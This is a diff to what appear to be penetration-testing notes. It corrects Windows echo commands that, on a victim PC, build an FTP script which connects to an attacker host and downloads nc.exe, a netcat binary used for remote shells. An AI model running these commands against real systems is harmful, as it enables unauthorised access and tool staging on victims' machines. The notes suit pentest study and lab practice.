@@ -23,12 +23,13 @@ In attacker PC, run setupftp.sh
 * /setupftp.sh
 
 In victim PC, use "echo" to create a file with FTP commands. Replace ftpuser/ftppassword. "bin" is binary mode.
+* **SHOULD not have spaces before >>**
 * echo open attacker_ip 21> ftp.txt
-* echo USER ftpuser >> ftp.txt
-* echo ftppassword >> ftp.txt
-* echo bin >> ftp.txt
-* echo GET nc.exe >> ftp.txt
-* echo bye >> ftp.txt
+* echo USER ftpuser>> ftp.txt
+* echo ftppassword>> ftp.txt
+* echo bin>> ftp.txt
+* echo GET nc.exe>> ftp.txt
+* echo bye>> ftp.txt
 * ftp -v -n -s:ftp.txt
 
 ## Copy and paste to non-interactive remote shell
